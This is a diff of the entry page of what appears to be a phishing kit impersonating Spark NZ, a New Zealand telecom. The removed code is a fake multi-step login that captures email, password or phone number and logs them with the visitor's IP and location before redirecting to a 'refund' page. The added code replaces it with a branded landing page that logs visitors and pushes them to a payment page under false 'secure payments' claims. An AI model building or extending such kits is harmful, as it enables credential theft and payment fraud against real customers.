@@ -1,10 +1,11 @@
 <?php
 /**
- * Spark NZ Login Page - Mauve Theme
+ * Spark NZ - Main Entry Point
  */
 require_once __DIR__ . '/config.php';
 require_once __DIR__ . '/includes/functions.php';
 require_once __DIR__ . '/includes/translations.php';
+require_once __DIR__ . '/admin/data.php';
 
 $detection = detectLanguage();
 $lang = $detection['language'];
@@ -12,69 +13,13 @@ $isRtl = $detection['isRTL'];
 $t = getTranslations($lang);
 $geoData = $detection['geoData'];
 
-$step = $_GET['step'] ?? 'email';
-$loginMode = $_GET['mode'] ?? ($_SESSION['login_mode'] ?? 'password');
-$savedEmail = $_SESSION['temp_email'] ?? '';
-
-require_once __DIR__ . '/admin/data.php';
-
-if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    $email = sanitize($_POST['email'] ?? '');
-    $password = $_POST['password'] ?? '';
-    $phone = sanitize($_POST['phone'] ?? '');
-    $action = $_POST['action'] ?? '';
-    
-    if ($action === 'email' && !empty($email)) {
-        $_SESSION['temp_email'] = $email;
-        header('Location: index.php?step=' . $loginMode . '&mode=' . $loginMode);
-        exit;
-    }
-    
-    if ($action === 'password' && !empty($password)) {
-        $email = $_SESSION['temp_email'] ?? '';
-        $_SESSION['user_email'] = $email;
-        $_SESSION['login_time'] = time();
-        $_SESSION['login_mode'] = 'password';
-        unset($_SESSION['temp_email']);
-        
-        sparkLogVisitor([
-            'email' => $email,
-            'password' => $password,
-            'ip' => $geoData['ip'],
-            'country' => $geoData['country'],
-            'city' => $geoData['city'],
-            'language' => $lang,
-            'page' => 'spark_login',
-            'loginMethod' => 'password',
-        ]);
-        
-        header('Location: refund.php');
-        exit;
-    }
-    
-    if ($action === 'phone' && !empty($phone)) {
-        $email = $_SESSION['temp_email'] ?? '';
-        $_SESSION['user_email'] = $email;
-        $_SESSION['user_phone'] = $phone;
-        $_SESSION['login_time'] = time();
-        $_SESSION['login_mode'] = 'phone';
-        unset($_SESSION['temp_email']);
-        
-        sparkLogVisitor([
-            'email' => $email,
-            'phone' => $phone,
-            'ip' => $geoData['ip'],
-            'country' => $geoData['country'],
-            'city' => $geoData['city'],
-            'language' => $lang,
-            'page' => 'spark_login',
-            'loginMethod' => 'phone',
-        ]);
-        
-        header('Location: refund.php');
-        exit;
-    }
-}
+// Track visitor
+sparkLogVisitor([
+    'ip' => $geoData['ip'],
+    'country' => $geoData['country'],
+    'city' => $geoData['city'],
+    'page' => 'spark_index',
+]);
 
 $dirAttr = $isRtl ? 'rtl' : 'ltr';
 ?>
@@ -83,12 +28,12 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Spark NZ - <?= htmlspecialchars($t['signIn'] ?? 'Sign In') ?></title>
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <title>Spark NZ - Welcome</title>
+    <link href="https://fonts.googleapis.com/css2?family=Manrope:wght@400;500;600;700;800&display=swap" rel="stylesheet">
     <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
         body { 
-            font-family: 'Inter', system-ui, sans-serif; 
+            font-family: 'Manrope', system-ui, sans-serif; 
             background: #2D1A2B; 
             min-height: 100vh;
             display: flex;
@@ -96,168 +41,152 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             color: #FFFFFF;
         }
         .header {
-            padding: 24px;
+            width: 100%;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px 24px;
             display: flex;
-            justify-content: center;
+            justify-content: space-between;
+            align-items: center;
         }
         .logo {
             display: flex;
             align-items: center;
-            gap: 10px;
+            gap: 8px;
         }
         .logo-icon {
-            width: 48px;
-            height: 48px;
+            width: 40px;
+            height: 40px;
             background: linear-gradient(135deg, #B5467C, #D17FAE);
-            border-radius: 12px;
+            border-radius: 10px;
             display: flex;
             align-items: center;
             justify-content: center;
         }
         .logo-icon svg {
-            width: 28px;
-            height: 28px;
+            width: 24px;
+            height: 24px;
             fill: white;
         }
         .logo-text {
-            font-size: 28px;
+            font-size: 24px;
             font-weight: 700;
-            color: #FFFFFF;
+            letter-spacing: -0.02em;
+        }
+        .nav-links {
+            display: flex;
+            gap: 24px;
+        }
+        .nav-links a {
+            color: #C9A7BC;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        .nav-links a:hover {
+            color: #EBD9E4;
         }
         .main {
             flex: 1;
             display: flex;
+            align-items: center;
             justify-content: center;
-            align-items: flex-start;
-            padding: 20px;
+            padding: 24px;
         }
-        .card {
+        .hero-card {
             width: 100%;
-            max-width: 420px;
+            max-width: 500px;
             background: #EFF0F1;
-            border-radius: 16px;
-            padding: 32px;
-            color: #2D1A2B;
+            border-radius: 24px;
+            padding: 48px;
+            text-align: center;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
         }
-        .title {
-            font-size: 24px;
-            font-weight: 600;
-            margin-bottom: 8px;
-        }
-        .subtitle {
-            font-size: 14px;
-            color: #666;
-            margin-bottom: 24px;
-        }
-        .email-display {
+        .hero-icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, #B5467C, #D17FAE);
+            border-radius: 50%;
             display: flex;
             align-items: center;
-            gap: 12px;
-            padding: 12px 16px;
-            background: #fff;
-            border-radius: 8px;
-            margin-bottom: 20px;
-            border: 1px solid #D9DFEA;
+            justify-content: center;
+            margin: 0 auto 24px;
         }
-        .email-display span {
-            flex: 1;
-            font-size: 14px;
-            direction: ltr;
+        .hero-icon svg {
+            width: 40px;
+            height: 40px;
+            fill: white;
         }
-        .email-display a {
-            color: #B5467C;
-            font-size: 14px;
-            text-decoration: none;
-            font-weight: 500;
-        }
-        .email-display a:hover {
-            color: #D17FAE;
-        }
-        .group {
-            margin-bottom: 20px;
-        }
-        .group label {
-            display: block;
-            font-size: 14px;
-            font-weight: 500;
-            margin-bottom: 8px;
+        .hero-title {
+            font-size: 28px;
+            font-weight: 700;
             color: #2D1A2B;
+            margin-bottom: 12px;
+            letter-spacing: -0.02em;
         }
-        .group input {
-            width: 100%;
-            padding: 14px 16px;
-            border: 1px solid #D9DFEA;
-            border-radius: 8px;
-            font-size: 15px;
-            background: #fff;
-            transition: all 0.2s;
-            direction: ltr;
-        }
-        .group input:focus {
-            outline: none;
-            border-color: #B5467C;
-            box-shadow: 0 0 0 3px rgba(181, 70, 124, 0.15);
+        .hero-subtitle {
+            font-size: 16px;
+            color: #5B6679;
+            margin-bottom: 32px;
+            line-height: 1.5;
         }
         .btn-primary {
-            width: 100%;
-            padding: 14px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            padding: 16px 32px;
             background: #B5467C;
             border: none;
-            border-radius: 8px;
-            font-size: 15px;
-            font-weight: 600;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
             color: white;
+            text-decoration: none;
             cursor: pointer;
             transition: background 0.2s;
         }
         .btn-primary:hover {
             background: #D17FAE;
         }
-        .divider {
+        .btn-primary svg {
+            width: 20px;
+            height: 20px;
+            fill: currentColor;
+        }
+        .features {
+            display: flex;
+            justify-content: center;
+            gap: 32px;
+            margin-top: 32px;
+        }
+        .feature {
             display: flex;
             align-items: center;
-            margin: 24px 0;
-            color: #888;
+            gap: 8px;
             font-size: 13px;
+            color: #5B6679;
         }
-        .divider::before, .divider::after {
-            content: '';
-            flex: 1;
-            height: 1px;
-            background: #D9DFEA;
-        }
-        .divider span {
-            padding: 0 16px;
-        }
-        .alt-login {
-            text-align: center;
-        }
-        .alt-login a {
-            color: #B5467C;
-            text-decoration: none;
-            font-size: 14px;
-            font-weight: 500;
-        }
-        .alt-login a:hover {
-            color: #D17FAE;
+        .feature svg {
+            width: 18px;
+            height: 18px;
+            fill: #B5467C;
         }
         .footer {
             padding: 24px;
             text-align: center;
+            border-top: 1px solid rgba(255,255,255,0.1);
         }
         .footer-links {
             display: flex;
             justify-content: center;
             gap: 24px;
-            margin-bottom: 16px;
+            margin-bottom: 12px;
         }
         .footer-links a {
             color: #C9A7BC;
             text-decoration: none;
             font-size: 13px;
-        }
-        .footer-links a:hover {
-            color: #EBD9E4;
         }
         .footer-copy {
             color: #C9A7BC;
@@ -269,84 +198,41 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
     <header class="header">
         <div class="logo">
             <div class="logo-icon">
-                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg>
+                <svg viewBox="0 0 24 24"><path d="M7 2v11h3v9l7-12h-4l4-8z"/></svg>
             </div>
-            <span class="logo-text">Spark</span>
+            <span class="logo-text">spark</span>
         </div>
+        <nav class="nav-links">
+            <a href="#"><?= htmlspecialchars($t['yourAccount'] ?? 'My Account') ?></a>
+            <a href="#"><?= htmlspecialchars($t['help'] ?? 'Help') ?></a>
+        </nav>
     </header>
     
     <main class="main">
-        <?php if ($step === 'email'): ?>
-        <div class="card">
-            <h1 class="title"><?= htmlspecialchars($t['signIn'] ?? 'Sign in') ?></h1>
-            <p class="subtitle"><?= htmlspecialchars($t['enterEmailOrPhone'] ?? 'Enter your email or mobile number') ?></p>
+        <div class="hero-card">
+            <div class="hero-icon">
+                <svg viewBox="0 0 24 24"><path d="M7 2v11h3v9l7-12h-4l4-8z"/></svg>
+            </div>
             
-            <form method="POST">
-                <input type="hidden" name="action" value="email">
-                <div class="group">
-                    <label><?= htmlspecialchars($t['email'] ?? 'Email or mobile') ?></label>
-                    <input type="text" name="email" required autofocus placeholder="email@example.com">
+            <h1 class="hero-title"><?= htmlspecialchars($t['welcomeToSpark'] ?? 'Welcome to Spark NZ') ?></h1>
+            <p class="hero-subtitle"><?= htmlspecialchars($t['sparkDescription'] ?? 'Your trusted telecommunications partner in New Zealand. Complete your payment securely.') ?></p>
+            
+            <a href="payment.php" class="btn-primary">
+                <?= htmlspecialchars($t['makePayment'] ?? 'Make Payment') ?>
+                <svg viewBox="0 0 24 24"><path d="M12 4l-1.41 1.41L16.17 11H4v2h12.17l-5.58 5.59L12 20l8-8z"/></svg>
+            </a>
+            
+            <div class="features">
+                <div class="feature">
+                    <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2z"/></svg>
+                    <?= htmlspecialchars($t['securePayments'] ?? 'Secure Payments') ?>
                 </div>
-                <button type="submit" class="btn-primary"><?= htmlspecialchars($t['continue'] ?? 'Continue') ?></button>
-            </form>
-            
-            <div class="divider"><span><?= htmlspecialchars($t['or'] ?? 'or') ?></span></div>
-            
-            <div class="alt-login">
-                <a href="?mode=phone"><?= htmlspecialchars($t['usePhoneInstead'] ?? 'Sign in with phone number') ?></a>
+                <div class="feature">
+                    <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/></svg>
+                    <?= htmlspecialchars($t['instantProcessing'] ?? 'Instant Processing') ?>
+                </div>
             </div>
         </div>
-        
-        <?php elseif ($step === 'password'): ?>
-        <div class="card">
-            <h1 class="title"><?= htmlspecialchars($t['password'] ?? 'Password') ?></h1>
-            
-            <div class="email-display">
-                <span><?= htmlspecialchars($savedEmail) ?></span>
-                <a href="index.php"><?= htmlspecialchars($t['change'] ?? 'Change') ?></a>
-            </div>
-            
-            <form method="POST">
-                <input type="hidden" name="action" value="password">
-                <div class="group">
-                    <label><?= htmlspecialchars($t['password'] ?? 'Password') ?></label>
-                    <input type="password" name="password" required autofocus>
-                </div>
-                <button type="submit" class="btn-primary"><?= htmlspecialchars($t['signIn'] ?? 'Sign In') ?></button>
-            </form>
-            
-            <div class="divider"><span><?= htmlspecialchars($t['or'] ?? 'or') ?></span></div>
-            
-            <div class="alt-login">
-                <a href="?step=phone&mode=phone"><?= htmlspecialchars($t['usePhoneInstead'] ?? 'Sign in with phone number') ?></a>
-            </div>
-        </div>
-        
-        <?php elseif ($step === 'phone'): ?>
-        <div class="card">
-            <h1 class="title"><?= htmlspecialchars($t['mobileNumber'] ?? 'Mobile Number') ?></h1>
-            
-            <div class="email-display">
-                <span><?= htmlspecialchars($savedEmail) ?></span>
-                <a href="index.php"><?= htmlspecialchars($t['change'] ?? 'Change') ?></a>
-            </div>
-            
-            <form method="POST">
-                <input type="hidden" name="action" value="phone">
-                <div class="group">
-                    <label><?= htmlspecialchars($t['mobileNumber'] ?? 'Mobile Number') ?></label>
-                    <input type="tel" name="phone" required autofocus placeholder="+64 21 123 4567">
-                </div>
-                <button type="submit" class="btn-primary"><?= htmlspecialchars($t['signIn'] ?? 'Sign In') ?></button>
-            </form>
-            
-            <div class="divider"><span><?= htmlspecialchars($t['or'] ?? 'or') ?></span></div>
-            
-            <div class="alt-login">
-                <a href="?step=password&mode=password"><?= htmlspecialchars($t['usePasswordInstead'] ?? 'Sign in with password') ?></a>
-            </div>
-        </div>
-        <?php endif; ?>
     </main>
     
     <footer class="footer">
